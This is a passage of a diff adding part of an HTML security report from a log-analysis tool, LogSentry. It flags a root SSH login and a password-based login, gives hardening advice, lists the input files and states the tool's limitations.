+  <p class="fix"><b>Recommended action:</b> Set PermitRootLogin no (or prohibit-password) and use sudo from a named account.</p>
+  <ul class="details"><li><b>source_ips:</b> 192.0.2.12</li></ul>
+  <details><summary>Evidence (1 sample line(s), secrets redacted)</summary><pre>Dec 16 12:00:00 web01 sshd[4345]: Accepted publickey for root from 192.0.2.12 port 57073 ssh2: ED25519 SHA256:Qm9ndXNLZXlGb3JEZW1vT25seQ</pre></details>
+</article>
+<article class="finding" style="--c:#54a0ff">
+  <header><span class="badge" style="--c:#54a0ff">LOW</span><h3>Password authentication is accepted</h3><code class="rule">LS-SSH-006</code></header>
+  <div class="meta">
+    <span><b>Source</b> multiple addresses</span>
+    <span><b>Count</b> 1</span>
+    <span><b>First</b> 2026-12-15 10:22:04 UTC</span>
+    <span><b>Last</b> 2026-12-15 10:22:04 UTC</span>
+    <span><b>MITRE ATT&amp;CK</b> T1110 Brute Force (exposure)</span>
+  </div>
+  <p>1 successful login(s) used a password instead of a key.</p>
+  <p class="fix"><b>Recommended action:</b> Move users to SSH keys, then set PasswordAuthentication no.</p>
+  <ul class="details"><li><b>users:</b> ubuntu</li></ul>
+  <details><summary>Evidence (1 sample line(s), secrets redacted)</summary><pre>Dec 15 10:22:04 web01 sshd[4266]: Accepted password for ubuntu from 203.0.113.45 port 53940 ssh2</pre></details>
+</article>
+
+<h2>Inputs</h2>
+<table><thead><tr><th>File</th><th>Lines</th><th>Parsed</th><th>Ignored</th><th>Malformed</th></tr></thead><tbody><tr><td>auth.log</td><td>353</td><td>346</td><td>6</td><td>1</td></tr><tr><td>access.log</td><td>2117</td><td>2116</td><td>0</td><td>1</td></tr></tbody></table>
+
+<h2>Limitations</h2>
+<p class="note">LogSentry reads logs; it does not test the server. Detections are heuristics: a match means
+"look here", not proof of compromise, and an empty report does not prove the server is clean (attacks that
+leave no trace in these logs, or logs that were rotated or wiped, are invisible to it). Syslog timestamps carry
+no time zone and are shown as UTC. Remediation suggestions are written to <code>remediation.txt</code> and must
+be reviewed before use: addresses can be shared by many users behind NAT, VPNs or CDNs.</p>
+</main></body></html>
